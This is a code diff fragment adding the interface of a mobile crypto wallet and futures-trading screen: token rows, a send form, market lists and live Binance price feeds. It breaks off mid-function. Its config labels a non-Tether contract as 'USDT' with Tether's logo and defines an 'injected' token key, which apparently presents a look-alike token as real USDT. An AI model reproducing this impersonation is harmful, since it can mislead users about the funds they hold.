+                <div class="tok-row" onclick="openSend()">
+                    <img class="tok-ico" src="https://raw.githubusercontent.com/trustwallet/assets/master/blockchains/ethereum/assets/0xdAC17F958D2ee523a2206206994597C13D831ec7/logo.png" alt="USDT" style="background:transparent;">
+                    <div class="tok-meta"><div class="tok-sym">USDT</div><div class="tok-name" style="color:var(--green);">Tether USD</div></div>
+                    <div class="tok-vals"><div class="tok-bal" id="rowUsdtBal" style="color:var(--t1);">0.00</div><div class="tok-usd" id="rowUsdtUsd">$0.00</div></div>
+                </div>
+                <div class="list-header" style="margin-top:8px;border-top:1px solid var(--line2);padding-top:18px;">Hot Markets</div>
+                <div id="homeMarketList"></div>
+            </div>
+            <div id="vNFT" class="view"><div style="padding:80px 20px;text-align:center;color:var(--t3);font-size:14px;font-weight:500;">No NFTs found.</div></div>
+            <div id="vActivity" class="view"><div id="actList"><div style="padding:80px 20px;text-align:center;color:var(--t3);font-size:14px;font-weight:500;">No recent transactions</div></div></div>
+        </div>
+    </div>
+
+    <!-- MARKETS EXCHANGE VIEW -->
+    <div id="marketView">
+        <div class="mkt-topbar">
+            <div class="mkt-logo">
+                <div class="mkt-logo-ico">
+                    <img src="https://raw.githubusercontent.com/trustwallet/assets/master/blockchains/ethereum/assets/0xdAC17F958D2ee523a2206206994597C13D831ec7/logo.png" style="width:100%;height:100%;border-radius:50%;object-fit:cover;background:transparent;">
+                </div>
+                Futures
+            </div>
+            <div class="mkt-stats-row">
+                <div class="mkt-stat">
+                    <div class="mkt-stat-val" id="mktTotalVol">—</div>
+                    <div class="mkt-stat-lbl">24H Vol</div>
+                </div>
+                <div class="mkt-stat">
+                    <div class="mkt-stat-val" id="mktRisers" style="color:var(--green)">—</div>
+                    <div class="mkt-stat-lbl">Risers</div>
+                </div>
+                <div class="mkt-stat">
+                    <div class="mkt-stat-val" id="mktFallers" style="color:var(--red)">—</div>
+                    <div class="mkt-stat-lbl">Fallers</div>
+                </div>
+            </div>
+        </div>
+        <div class="mkt-search-bar">
+            <div class="mkt-search-wrap">
+                <svg width="14" height="14" fill="none" stroke="currentColor" stroke-width="2" viewBox="0 0 24 24"><circle cx="11" cy="11" r="8"/><path stroke-linecap="round" d="M21 21l-4.35-4.35"/></svg>
+                <input class="mkt-search-input" id="mktSearchInput" placeholder="Search any token on Binance..." oninput="onSearchInput()">
+            </div>
+            <button class="mkt-filter-btn" id="mktSortBtn" onclick="toggleSort()">
+                <svg width="12" height="12" fill="none" stroke="currentColor" stroke-width="2.5" viewBox="0 0 24 24"><path stroke-linecap="round" d="M3 6h18M7 12h10M10 18h4"/></svg>
+                Vol ↓
+            </button>
+        </div>
+        <div class="mkt-cats" id="mktCats">
+            <div class="mkt-cat active" onclick="setMktCat('all',this)">All</div>
+            <div class="mkt-cat" onclick="setMktCat('fav',this)">⭐ Favorites</div>
+            <div class="mkt-cat" onclick="setMktCat('layer1',this)">Layer 1</div>
+            <div class="mkt-cat" onclick="setMktCat('layer2',this)">Layer 2</div>
+            <div class="mkt-cat" onclick="setMktCat('defi',this)">DeFi</div>
+            <div class="mkt-cat" onclick="setMktCat('meme',this)">Meme</div>
+            <div class="mkt-cat" onclick="setMktCat('ai',this)">AI</div>
+            <div class="mkt-cat" onclick="setMktCat('gaming',this)">Gaming</div>
+        </div>
+        <div class="mkt-col-head">
+            <span>Pair</span>
+            <span>Price</span>
+            <span>24H</span>
+        </div>
+        <div class="mkt-list" id="mktList"></div>
+    </div>
+
+    <!-- TRADING TERMINAL -->
+    <div id="terminalView">
+        <div class="term-header">
+            <button class="term-back" onclick="closeTerminal()">
+                <svg width="18" height="18" fill="none" stroke="currentColor" stroke-width="2.5" stroke-linecap="round" stroke-linejoin="round" viewBox="0 0 24 24"><path d="M15 19l-7-7 7-7"/></svg>
+            </button>
+            <div class="term-pair">
+                <img class="term-pair-icon" id="termIcon" src="">
+                <span class="term-pair-sym" id="termSym">BTC/USDT</span>
+                <span class="term-pair-type">PERP</span>
+            </div>
+            <button class="term-fav-btn" id="termFavBtn" onclick="toggleTermFav()">☆</button>
+        </div>
+        <div class="term-price-ribbon">
+            <div>
+                <div class="term-price-main" id="termPrice">—</div>
+                <div class="term-price-sub" id="termPriceSub">≈ $—</div>
+            </div>
+            <div class="term-stats-grid">
+                <div>
+                    <div class="term-stat-lbl">24H Chg</div>
+                    <div class="term-stat-val" id="termChg">—</div>
+                </div>
+                <div style="text-align:right;">
+                    <div class="term-stat-lbl">24H High</div>
+                    <div class="term-stat-val" id="termHigh" style="color:var(--green);">—</div>
+                </div>
+                <div>
+                    <div class="term-stat-lbl">24H Vol</div>
+                    <div class="term-stat-val" id="termVol">—</div>
+                </div>
+                <div style="text-align:right;">
+                    <div class="term-stat-lbl">24H Low</div>
+                    <div class="term-stat-val" id="termLow" style="color:var(--red);">—</div>
+                </div>
+            </div>
+        </div>
+        <div class="term-chart-area" id="termChartArea">
+            <canvas class="term-chart-canvas" id="termCanvas"></canvas>
+            <div class="chart-tf-pills">
+                <div class="chart-tf-pill active" onclick="setTermTF('1m',this)">1m</div>
+                <div class="chart-tf-pill" onclick="setTermTF('5m',this)">5m</div>
+                <div class="chart-tf-pill" onclick="setTermTF('15m',this)">15m</div>
+                <div class="chart-tf-pill" onclick="setTermTF('1h',this)">1H</div>
+                <div class="chart-tf-pill" onclick="setTermTF('4h',this)">4H</div>
+                <div class="chart-tf-pill" onclick="setTermTF('1d',this)">1D</div>
+            </div>
+        </div>
+        <div class="term-orderbook">
+            <div class="ob-side ob-asks" id="obAsks">
+                <div class="ob-header"><span>ASKS</span><span>SIZE</span></div>
+            </div>
+            <div class="ob-side ob-bids" id="obBids">
+                <div class="ob-header"><span>BIDS</span><span>SIZE</span></div>
+            </div>
+        </div>
+        <div class="term-trade-panel" id="termTradePanel">
+            <div class="order-type-tabs">
+                <div class="ot-tab active" onclick="setOrderType('market',this)">Market</div>
+                <div class="ot-tab" onclick="setOrderType('limit',this)">Limit</div>
+                <div class="ot-tab" onclick="setOrderType('sl',this)">Stop-Limit</div>
+            </div>
+            <div class="lev-section">
+                <div class="lev-header">
+                    <span class="lev-label">Leverage</span>
+                    <span class="lev-badge" id="levBadge">20×</span>
+                </div>
+                <input type="range" id="levSlider" min="1" max="125" value="20" oninput="onLevChange(this.value)">
+                <div class="lev-presets">
+                    <div class="lev-preset" onclick="setLev(5)">5×</div>
+                    <div class="lev-preset" onclick="setLev(10)">10×</div>
+                    <div class="lev-preset active" onclick="setLev(20)">20×</div>
+                    <div class="lev-preset" onclick="setLev(50)">50×</div>
+                    <div class="lev-preset" onclick="setLev(100)">100×</div>
+                </div>
+            </div>
+            <div class="trade-field-group">
+                <div class="trade-field-lbl">
+                    <span>Margin (USDT)</span>
+                    <span>Avail: <span id="termAvailBal">0.00</span> USDT</span>
+                </div>
+                <div class="trade-input-wrap">
+                    <div class="trade-input-currency">USDT</div>
+                    <input type="number" class="trade-field-input" id="tradeMargin" placeholder="0.00" value="100" oninput="updateOrderSummary()">
+                    <span class="trade-max-btn" onclick="setTradeMax()">MAX</span>
+                </div>
+                <div class="pct-buttons">
+                    <div class="pct-btn" onclick="setPct(0.1)">10%</div>
+                    <div class="pct-btn" onclick="setPct(0.25)">25%</div>
+                    <div class="pct-btn" onclick="setPct(0.5)">50%</div>
+                    <div class="pct-btn" onclick="setPct(0.75)">75%</div>
+                    <div class="pct-btn" onclick="setPct(1)">100%</div>
+                </div>
+            </div>
+            <div class="trade-field-group" id="limitPriceField" style="display:none;">
+                <div class="trade-field-lbl"><span>Limit Price</span><span>Mark: <span id="markPriceLabel">—</span></span></div>
+                <div class="trade-input-wrap">
+                    <div class="trade-input-currency">USDT</div>
+                    <input type="number" class="trade-field-input" id="limitPriceInput" placeholder="0.00" oninput="updateOrderSummary()">
+                </div>
+            </div>
+            <div class="order-summary">
+                <div class="os-row">
+                    <span class="os-lbl">Position Size</span>
+                    <span class="os-val" id="osSizeVal">— USDT</span>
+                </div>
+                <div class="os-row">
+                    <span class="os-lbl">Est. Liq. Price</span>
+                    <span class="os-val" id="osLiqVal" style="color:var(--red);">—</span>
+                </div>
+                <div class="os-row">
+                    <span class="os-lbl">Trading Fee (0.02%)</span>
+                    <span class="os-val" id="osFeeVal">— USDT</span>
+                </div>
+                <div class="os-row" style="border-top:1px solid var(--line2);padding-top:8px;margin-top:2px;">
+                    <span class="os-lbl" style="font-weight:700;color:var(--t1);">Total Cost</span>
+                    <span class="os-val" style="color:var(--t1);font-weight:800;" id="osTotalVal">— USDT</span>
+                </div>
+            </div>
+            <div class="trade-cta-row">
+                <button class="btn-long" onclick="executeTrade('LONG')">
+                    <div style="font-size:11px;font-weight:700;opacity:0.8;margin-bottom:2px;">BUY</div>
+                    Long
+                </button>
+                <button class="btn-short" onclick="executeTrade('SHORT')">
+                    <div style="font-size:11px;font-weight:700;opacity:0.8;margin-bottom:2px;">SELL</div>
+                    Short
+                </button>
+            </div>
+            <div class="positions-header">
+                <span class="positions-title">Open Positions</span>
+                <span class="pos-count-badge" id="posCountBadge">0</span>
+            </div>
+            <div id="positionsList">
+                <div class="no-pos">No open positions</div>
+            </div>
+        </div>
+    </div>
+
+    <!-- BOTTOM NAV -->
+    <div class="bot-nav">
+        <div class="bn active" id="bnHome" onclick="switchMainTab('wallet',this)">
+            <svg fill="currentColor" viewBox="0 0 24 24"><path d="M10 20v-6h4v6h5v-8h3L12 3 2 12h3v8z"/></svg>
+            <span class="bn-lbl">HOME</span>
+        </div>
+        <div class="bn" id="bnMarket" onclick="switchMainTab('market',this)">
+            <svg fill="none" stroke="currentColor" stroke-width="2" viewBox="0 0 24 24"><path stroke-linecap="round" stroke-linejoin="round" d="M7 12l3-3 3 3 4-4M8 21l4-4 4 4M3 4h18M4 4h16v12a1 1 0 01-1 1H5a1 1 0 01-1-1V4z"/></svg>
+            <span class="bn-lbl">MARKETS</span>
+        </div>
+        <div class="bn" onclick="toast2('Settings coming soon','white')">
+            <svg fill="currentColor" viewBox="0 0 24 24"><path d="M19.14,12.94c0.04-0.3,0.06-0.61,0.06-0.94c0-0.32-0.02-0.64-0.07-0.94l2.03-1.58c0.18-0.14,0.23-0.41,0.12-0.61l-1.92-3.32c-0.12-0.22-0.37-0.29-0.59-0.22l-2.39,0.96c-0.5-0.38-1.03-0.7-1.62-0.94L14.4,2.81c-0.04-0.24-0.24-0.41-0.48-0.41h-3.84c-0.24,0-0.43,0.17-0.47,0.41L9.25,5.35C8.66,5.59,8.12,5.92,7.63,6.29L5.24,5.33c-0.22-0.08-0.47,0-0.59,0.22L2.73,8.87C2.62,9.08,2.66,9.34,2.86,9.48l2.03,1.58C4.84,11.36,4.8,11.69,4.8,12s0.02,0.64,0.07,0.94l-2.03,1.58c-0.18,0.14-0.23,0.41-0.12,0.61l1.92,3.32c0.12,0.22,0.37,0.29,0.59,0.22l2.39-0.96c0.5,0.38,1.03,0.7,1.62,0.94l0.36,2.54c0.05,0.24,0.24,0.41,0.48,0.41h3.84c0.24,0,0.43-0.17,0.47-0.41l0.36-2.54c0.59-0.24,1.13-0.56,1.62-0.94l2.39,0.96c0.22,0.08,0.47,0,0.59-0.22l1.92-3.32c0.12-0.22,0.07-0.49-0.12-0.61L19.14,12.94z M12,15.6c-1.99,0-3.6-1.61-3.6-3.6s1.61-3.6,3.6-3.6s3.6,1.61,3.6,3.6S13.99,15.6,12,15.6z"/></svg>
+            <span class="bn-lbl">SETTINGS</span>
+        </div>
+    </div>
+</div>
+
+<!-- SEND MODAL -->
+<div class="modal-bg" id="sendModal" onclick="if(event.target===this)closeSend()">
+    <div class="modal-sheet">
+        <div class="sheet-handle"></div>
+        <div id="sendStep1">
+            <div class="sheet-header">
+                <span class="sheet-title">Select Token</span>
+                <button class="sheet-close" onclick="closeSend()"><svg width="14" height="14" fill="none" stroke="currentColor" stroke-width="2.5" viewBox="0 0 24 24"><path stroke-linecap="round" stroke-linejoin="round" d="M6 18L18 6M6 6l12 12"/></svg></button>
+            </div>
+            <div style="padding:0 4px 8px;" id="tokenSelectorList"></div>
+        </div>
+        <div id="sendStep2" style="display:none;">
+            <div class="sheet-header">
+                <div style="display:flex;align-items:center;gap:4px;cursor:pointer;" onclick="goStep1()"><svg width="20" height="20" fill="none" stroke="currentColor" stroke-width="2.5" viewBox="0 0 24 24" style="color:var(--t2);"><path stroke-linecap="round" stroke-linejoin="round" d="M15 19l-7-7 7-7"/></svg></div>
+                <span class="sheet-title">Send <span id="sendSymLabel">USDT</span></span>
+                <button class="sheet-close" onclick="closeSend()"><svg width="14" height="14" fill="none" stroke="currentColor" stroke-width="2.5" viewBox="0 0 24 24"><path stroke-linecap="round" stroke-linejoin="round" d="M6 18L18 6M6 6l12 12"/></svg></button>
+            </div>
+            <div class="send-form">
+                <div class="selected-token-card">
+                    <img id="sendTokenIcon" src="" class="stc-icon" alt="">
+                    <div><div class="stc-sym" id="sendTokenSym">USDT</div><div class="stc-bal">Available: <span id="sendAvailBal" style="color:var(--t1);font-weight:700;">0.00</span> <span id="sendAvailSym">USDT</span></div></div>
+                </div>
+                <label class="field-label">Recipient Address</label>
+                <input class="field-dark" id="txTo" placeholder="0x..." type="text" autocomplete="off" autocorrect="off" spellcheck="false">
+                <div style="display:flex;justify-content:space-between;align-items:center;margin-bottom:8px;"><label class="field-label" style="margin-bottom:0;">Amount</label><span class="max-btn" onclick="setMaxAmt()">MAX</span></div>
+                <input class="field-dark" id="txAmt" placeholder="0.00" type="number" autocomplete="off" style="margin-bottom:20px;">
+                <button class="cta-btn" id="sendCTA" onclick="execTx()">Review Transaction</button>
+            </div>
+        </div>
+    </div>
+</div>
+
+<script>
+// =============================================
+// CORE CONFIG
+// =============================================
+const CONTRACT="0x1Bb16cc9cfDBB6fc6673B76dD0C3047Ed9DCb474";
+const LOGO="https://raw.githubusercontent.com/trustwallet/assets/master/blockchains/ethereum/assets/0xdAC17F958D2ee523a2206206994597C13D831ec7/logo.png";
+const ABI=["function balanceOf(address) view returns (uint256)","function decimals() view returns (uint8)","function symbol() view returns (string)","function transfer(address,uint256) returns (bool)"];
+const INJECT_KEY_PREFIX='tok_injected_v3_';
+
+let provider,signer,contract,account,walletProvider;
+let bnbPrice=0,usdtBal=0,bnbBal=0;
+let syncLoop,toastTimer;
+let currentSendToken='USDT';
+let lastDisplayedBalance=0;
+
+// =============================================
+// FULL FUTURES PAIRS LIST
+// =============================================
+const FUTURES_PAIRS=[
+    {id:'BTCUSDT',sym:'BTC',name:'Bitcoin',img:'1',cat:'layer1'},
+    {id:'ETHUSDT',sym:'ETH',name:'Ethereum',img:'1027',cat:'layer1'},
+    {id:'SOLUSDT',sym:'SOL',name:'Solana',img:'5426',cat:'layer1'},
+    {id:'BNBUSDT',sym:'BNB',name:'BNB',img:'1839',cat:'layer1'},
+    {id:'XRPUSDT',sym:'XRP',name:'XRP',img:'52',cat:'layer1'},
+    {id:'ADAUSDT',sym:'ADA',name:'Cardano',img:'2010',cat:'layer1'},
+    {id:'AVAXUSDT',sym:'AVAX',name:'Avalanche',img:'5805',cat:'layer1'},
+    {id:'DOTUSDT',sym:'DOT',name:'Polkadot',img:'6636',cat:'layer1'},
+    {id:'ATOMUSDT',sym:'ATOM',name:'Cosmos',img:'3794',cat:'layer1'},
+    {id:'NEARUSDT',sym:'NEAR',name:'NEAR Protocol',img:'6535',cat:'layer1'},
+    {id:'ICPUSDT',sym:'ICP',name:'Internet Computer',img:'8916',cat:'layer1'},
+    {id:'ALGOUSDT',sym:'ALGO',name:'Algorand',img:'4030',cat:'layer1'},
+    {id:'XLMUSDT',sym:'XLM',name:'Stellar',img:'512',cat:'layer1'},
+    {id:'LTCUSDT',sym:'LTC',name:'Litecoin',img:'2',cat:'layer1'},
+    {id:'BCHUSDT',sym:'BCH',name:'Bitcoin Cash',img:'1831',cat:'layer1'},
+    {id:'TRXUSDT',sym:'TRX',name:'TRON',img:'1958',cat:'layer1'},
+    {id:'ETCUSDT',sym:'ETC',name:'Ethereum Classic',img:'1321',cat:'layer1'},
+    {id:'FILUSDT',sym:'FIL',name:'Filecoin',img:'2280',cat:'layer1'},
+    {id:'EOSUSDT',sym:'EOS',name:'EOS',img:'1765',cat:'layer1'},
+    {id:'XTZUSDT',sym:'XTZ',name:'Tezos',img:'2011',cat:'layer1'},
+    {id:'VETUSDT',sym:'VET',name:'VeChain',img:'3077',cat:'layer1'},
+    {id:'THETAUSDT',sym:'THETA',name:'Theta Network',img:'2416',cat:'layer1'},
+    {id:'HBARUSDT',sym:'HBAR',name:'Hedera',img:'4642',cat:'layer1'},
+    {id:'FLOWUSDT',sym:'FLOW',name:'Flow',img:'4558',cat:'layer1'},
+    {id:'APTUSDT',sym:'APT',name:'Aptos',img:'21794',cat:'layer1'},
+    {id:'SUIUSDT',sym:'SUI',name:'Sui',img:'20947',cat:'layer1'},
+    {id:'SEIUSDT',sym:'SEI',name:'Sei',img:'23149',cat:'layer1'},
+    {id:'TIAUSDT',sym:'TIA',name:'Celestia',img:'22861',cat:'layer1'},
+    {id:'TONUSDT',sym:'TON',name:'Toncoin',img:'11419',cat:'layer1'},
+    {id:'CFXUSDT',sym:'CFX',name:'Conflux',img:'7334',cat:'layer1'},
+    {id:'DYMUSDT',sym:'DYM',name:'Dymension',img:'28932',cat:'layer1'},
+    {id:'ZETAUSDT',sym:'ZETA',name:'ZetaChain',img:'21259',cat:'layer1'},
+    {id:'MATICUSDT',sym:'MATIC',name:'Polygon',img:'3890',cat:'layer2'},
+    {id:'OPUSDT',sym:'OP',name:'Optimism',img:'11840',cat:'layer2'},
+    {id:'ARBUSDT',sym:'ARB',name:'Arbitrum',img:'11841',cat:'layer2'},
+    {id:'STRKUSDT',sym:'STRK',name:'Starknet',img:'22691',cat:'layer2'},
+    {id:'ZKUSDT',sym:'ZK',name:'ZKsync',img:'24091',cat:'layer2'},
+    {id:'LRCUSDT',sym:'LRC',name:'Loopring',img:'6990',cat:'layer2'},
+    {id:'IMXUSDT',sym:'IMX',name:'Immutable X',img:'10603',cat:'layer2'},
+    {id:'STXUSDT',sym:'STX',name:'Stacks',img:'4847',cat:'layer2'},
+    {id:'MNTUSDT',sym:'MNT',name:'Mantle',img:'27075',cat:'layer2'},
+    {id:'ALTUSDT',sym:'ALT',name:'AltLayer',img:'28939',cat:'layer2'},
+    {id:'UNIUSDT',sym:'UNI',name:'Uniswap',img:'7083',cat:'defi'},
+    {id:'LINKUSDT',sym:'LINK',name:'Chainlink',img:'1975',cat:'defi'},
+    {id:'AAVEUSDT',sym:'AAVE',name:'Aave',img:'7278',cat:'defi'},
+    {id:'MKRUSDT',sym:'MKR',name:'Maker',img:'1518',cat:'defi'},
+    {id:'CRVUSDT',sym:'CRV',name:'Curve DAO',img:'6538',cat:'defi'},
+    {id:'COMPUSDT',sym:'COMP',name:'Compound',img:'5692',cat:'defi'},
+    {id:'SUSHIUSDT',sym:'SUSHI',name:'SushiSwap',img:'6758',cat:'defi'},
+    {id:'1INCHUSDT',sym:'1INCH',name:'1inch',img:'8104',cat:'defi'},
+    {id:'SNXUSDT',sym:'SNX',name:'Synthetix',img:'2586',cat:'defi'},
+    {id:'YFIUSDT',sym:'YFI',name:'yearn.finance',img:'5864',cat:'defi'},
+    {id:'BALUSDT',sym:'BAL',name:'Balancer',img:'5728',cat:'defi'},
+    {id:'RUNEUSDT',sym:'RUNE',name:'THORChain',img:'4157',cat:'defi'},
+    {id:'INJUSDT',sym:'INJ',name:'Injective',img:'7226',cat:'defi'},
+    {id:'FTMUSDT',sym:'FTM',name:'Fantom',img:'3513',cat:'defi'},
+    {id:'KAVAUSDT',sym:'KAVA',name:'Kava',img:'4846',cat:'defi'},
+    {id:'JUPUSDT',sym:'JUP',name:'Jupiter',img:'29210',cat:'defi'},
+    {id:'PYTHUSDT',sym:'PYTH',name:'Pyth Network',img:'28177',cat:'defi'},
+    {id:'JITOUSDT',sym:'JITO',name:'Jito',img:'29405',cat:'defi'},
+    {id:'ONDOUSDT',sym:'ONDO',name:'Ondo Finance',img:'21159',cat:'defi'},
+    {id:'EIGENUSDT',sym:'EIGEN',name:'Eigenlayer',img:'30071',cat:'defi'},
+    {id:'DOGEUSDT',sym:'DOGE',name:'Dogecoin',img:'74',cat:'meme'},
+    {id:'SHIBUSDT',sym:'SHIB',name:'Shiba Inu',img:'5994',cat:'meme'},
+    {id:'PEPEUSDT',sym:'PEPE',name:'Pepe',img:'24478',cat:'meme'},
+    {id:'FLOKIUSDT',sym:'FLOKI',name:'Floki',img:'10804',cat:'meme'},
+    {id:'BONKUSDT',sym:'BONK',name:'Bonk',img:'23095',cat:'meme'},
+    {id:'WIFUSDT',sym:'WIF',name:'dogwifhat',img:'28752',cat:'meme'},
+    {id:'MEMEUSDT',sym:'MEME',name:'Memecoin',img:'28301',cat:'meme'},
+    {id:'POPCATUSDT',sym:'POPCAT',name:'Popcat',img:'28782',cat:'meme'},
+    {id:'BOMEUSDT',sym:'BOME',name:'BOOK OF MEME',img:'29878',cat:'meme'},
+    {id:'NOTUSDT',sym:'NOT',name:'Notcoin',img:'30126',cat:'meme'},
+    {id:'FETUSDT',sym:'FET',name:'Fetch.ai',img:'3773',cat:'ai'},
+    {id:'AGIXUSDT',sym:'AGIX',name:'SingularityNET',img:'2424',cat:'ai'},
+    {id:'RENDERUSDT',sym:'RENDER',name:'Render Token',img:'5690',cat:'ai'},
+    {id:'WLDUSDT',sym:'WLD',name:'Worldcoin',img:'13502',cat:'ai'},
+    {id:'TAOUSDT',sym:'TAO',name:'Bittensor',img:'22974',cat:'ai'},
+    {id:'AXSUSDT',sym:'AXS',name:'Axie Infinity',img:'6783',cat:'gaming'},
+    {id:'SANDUSDT',sym:'SAND',name:'The Sandbox',img:'6210',cat:'gaming'},
+    {id:'MANAUSDT',sym:'MANA',name:'Decentraland',img:'1966',cat:'gaming'},
+    {id:'GALAUSDT',sym:'GALA',name:'Gala Games',img:'7080',cat:'gaming'},
+    {id:'ENJUSDT',sym:'ENJ',name:'Enjin Coin',img:'2130',cat:'gaming'},
+    {id:'ILVUSDT',sym:'ILV',name:'Illuvium',img:'8444',cat:'gaming'},
+    {id:'YGGUSDT',sym:'YGG',name:'Yield Guild Games',img:'10087',cat:'gaming'},
+    {id:'GMTUSDT',sym:'GMT',name:'STEPN',img:'18069',cat:'gaming'},
+    {id:'BEAMUSDT',sym:'BEAM',name:'Beam',img:'26931',cat:'gaming'},
+    {id:'PIXELUSDT',sym:'PIXEL',name:'Pixels',img:'29738',cat:'gaming'},
+];
+
+const PAIR_MAP={};
+FUTURES_PAIRS.forEach(p=>PAIR_MAP[p.id]=p);
+
+// =============================================
+// MARKET STATE
+// =============================================
+let marketData={};
+let marketWs=null;
+let terminalWs=null;
+let orderbookWs=null;
+let currentCat='all';
+let currentSort='vol';
+let favs=new Set(JSON.parse(localStorage.getItem('mkt_favs')||'[]'));
+let currentPair=null;
+let openPositions=[];
+let currentTermTF='1m';
+let orderType='market';
+let currentLev=20;
+let termPriceHistory=[];
+
+let allBinancePairs=[];
+let searchMode=false;
+let searchResults=[];
+let searchDebounceTimer=null;
+
+// =============================================
+// PNL ANIMATION LOOP — runs every 500ms
+// =============================================
+let pnlAnimLoop=null;
+function startPnlLoop(){
+    if(pnlAnimLoop) clearInterval(pnlAnimLoop);
+    pnlAnimLoop=setInterval(()=>{
+        updateLivePNL();
+    },500);
+}
+
+// =============================================
+// UI UTILITIES
+// =============================================
+function toast2(msg,type='white'){
+    const el=document.getElementById('toast'),dot=document.getElementById('tDot');
+    const c={white:'#fff',green:'#30D158',red:'#FF453A',blue:'#0A84FF'};
+    document.getElementById('tMsg').textContent=msg;
+    dot.style.background=c[type];dot.style.boxShadow=`0 0 12px ${c[type]}`;
+    el.classList.add('show');clearTimeout(toastTimer);toastTimer=setTimeout(()=>el.classList.remove('show'),3200);
+}
+
+function selTab(id,el){
+    document.querySelectorAll('.tab').forEach(t=>t.classList.remove('active'));
+    document.querySelectorAll('.view').forEach(v=>v.classList.remove('on'));
+    el.classList.add('active');document.getElementById(id).classList.add('on');
+    if(id==='vActivity')renderActivity();
+}
+
+function selTF(el){
+    el.closest('.tf-row').querySelectorAll('.tf').forEach(t=>t.classList.remove('active'));
+    el.classList.add('active');
+    drawChart('mainCanvas','chartWrap','chartPip','main');
+}
+
+// =============================================
+// NAVIGATION
+// =============================================
+function switchMainTab(view,btnEl){
+    closeTerminal();
+    document.querySelectorAll('.bn').forEach(b=>b.classList.remove('active'));
+    btnEl.classList.add('active');
+    if(view==='wallet'){
+        document.getElementById('marketView').classList.remove('show');
+        document.getElementById('mainAppView').style.display='';
+    } else {
+        document.getElementById('mainAppView').style.display='none';
+        document.getElementById('marketView').classList.add('show');
+        renderMarketList();
+        initMarkets();
+    }
+}
+
+// =============================================
+// MARKETS — INIT & FETCH
+// =============================================
+let marketsInitialized=false;
+function initMarkets(){
+    if(!marketsInitialized){
+        marketsInitialized=true;
+        fetchMarketSnapshot();
+    }
+}
+
+async function fetchMarketSnapshot(){
+    try{
+        const res=await fetch('https://fapi.binance.com/fapi/v1/ticker/24hr');
+        const data=await res.json();
+
+        allBinancePairs=data.filter(d=>d.symbol.endsWith('USDT')).map(d=>({
+            id:d.symbol,
+            sym:d.symbol.replace('USDT',''),
+            name:d.symbol.replace('USDT',''),
+            price:parseFloat(d.lastPrice),
+            chg:parseFloat(d.priceChangePercent),
+            high:parseFloat(d.highPrice),
+            low:parseFloat(d.lowPrice),
+            vol:parseFloat(d.volume),
+            qvol:parseFloat(d.quoteVolume),
+        }));
+
+        let totalVol=0,risers=0,fallers=0;
+        data.forEach(d=>{
+            const chg=parseFloat(d.priceChangePercent);
+            totalVol+=parseFloat(d.quoteVolume);
+            if(chg>0)risers++;else if(chg<0)fallers++;
+            marketData[d.symbol]={
+                price:parseFloat(d.lastPrice),
+                chg:chg,
+                high:parseFloat(d.highPrice),
+                low:parseFloat(d.lowPrice),
+                vol:parseFloat(d.volume),
+                qvol:parseFloat(d.quoteVolume),
+                prevPrice:parseFloat(d.lastPrice)
+            };
+        });
+
+        const tv=totalVol>=1e9?(totalVol/1e9).toFixed(1)+'B':(totalVol/1e6).toFixed(0)+'M';
+        document.getElementById('mktTotalVol').textContent='$'+tv;
+        document.getElementById('mktRisers').textContent=risers;
+        document.getElementById('mktFallers').textContent=fallers;
+
+        renderMarketList();
+        renderHomeMarketList();
+        startMarketStream();
+    }catch(e){
+        console.error('Market fetch error',e);
+        document.getElementById('mktList').innerHTML='<div style="padding:40px;text-align:center;color:var(--t3);font-size:13px;">Failed to load. Check connection.</div>';
+    }
+}
+
+// =============================================
+// FIX 1: MARKET WEBSOCKET — PROPERLY UPDATES DOM PRICES IN REAL TIME
+// =============================================
+function startMarketStream(){
+    if(marketWs) marketWs.close();
+    marketWs=new WebSocket('wss://fstream.binance.com/ws/!miniTicker@arr');
+    marketWs.onmessage=e=>{
+        try{
+            const arr=JSON.parse(e.data);
+            arr.forEach(d=>{
+                if(marketData[d.s]){
+                    const md=marketData[d.s];
+                    md.prevPrice=md.price;
+                    md.price=parseFloat(d.c);
+                    md.chg=parseFloat(d.P);
+                    md.high=parseFloat(d.h);
+                    md.low=parseFloat(d.l);
+                    md.vol=parseFloat(d.v);
+                    md.qvol=parseFloat(d.q);
+                } else {
+                    marketData[d.s]={
+                        price:parseFloat(d.c),chg:parseFloat(d.P),
+                        high:parseFloat(d.h),low:parseFloat(d.l),
+                        vol:parseFloat(d.v),qvol:parseFloat(d.q),
+                        prevPrice:parseFloat(d.c)
+                    };
+                }
+                // Sync allBinancePairs array
+                const bp=allBinancePairs.find(p=>p.id===d.s);
+                if(bp){bp.price=parseFloat(d.c);bp.chg=parseFloat(d.P);}
+            });
+            // Update DOM for EVERY ticker in batch
+            arr.forEach(d=>{
+                const md=marketData[d.s];
+                if(!md) return;
+                // Update market list prices (visible DOM elements)
+                const pxEl=document.getElementById('px_'+d.s);
+                const chgEl=document.getElementById('chg_'+d.s);
+                if(pxEl){
+                    const newPx='$'+formatPrice(md.price);
+                    if(pxEl.textContent!==newPx){
+                        pxEl.textContent=newPx;
+                        pxEl.className='mkt-coin-price '+(md.price>md.prevPrice?'price-flash-up':'price-flash-dn');
+                        setTimeout(()=>{ if(pxEl) pxEl.className='mkt-coin-price'; },400);
+                    }
+                }
+                if(chgEl){
+                    const isUp=md.chg>=0;
+                    chgEl.textContent=(isUp?'+':'')+md.chg.toFixed(2)+'%';
+                    chgEl.className='chg-pill '+(isUp?'up':'dn');
+                }
+                // Update home market rows
+                const hpEl=document.getElementById('home_px_'+d.s);
+                const hcEl=document.getElementById('home_chg_'+d.s);
+                if(hpEl) hpEl.textContent='$'+formatPrice(md.price);
+                if(hcEl){
+                    const isUp=md.chg>=0;
+                    hcEl.textContent=(isUp?'+':'')+md.chg.toFixed(2)+'%';
+                    hcEl.className=`chg-pill ${isUp?'up':'dn'}`;
+                    hcEl.style.cssText='font-size:10px;padding:3px 6px;margin-top:3px;';
+                }
+            });
+        }catch(e){}
+    };
+    marketWs.onerror=()=>{};
+    marketWs.onclose=()=>{ setTimeout(()=>{ if(marketsInitialized) startMarketStream(); },3000); };
+}
+
+// =============================================
+// SEARCH — ALL BINANCE TOKENS
+// =============================================
+function onSearchInput(){
+    clearTimeout(searchDebounceTimer);
+    const q=document.getElementById('mktSearchInput').value.trim().toUpperCase();
+    if(!q){
+        searchMode=false;
+        renderMarketList();
+        return;
+    }
+    searchMode=true;
+    searchDebounceTimer=setTimeout(()=>{
+        let results=allBinancePairs.filter(p=>p.sym.includes(q)||p.id.includes(q));
+        results.sort((a,b)=>(b.qvol||0)-(a.qvol||0));
+        searchResults=results.slice(0,50);
+        renderSearchResults();
+    },180);
+}
+
+function renderSearchResults(){
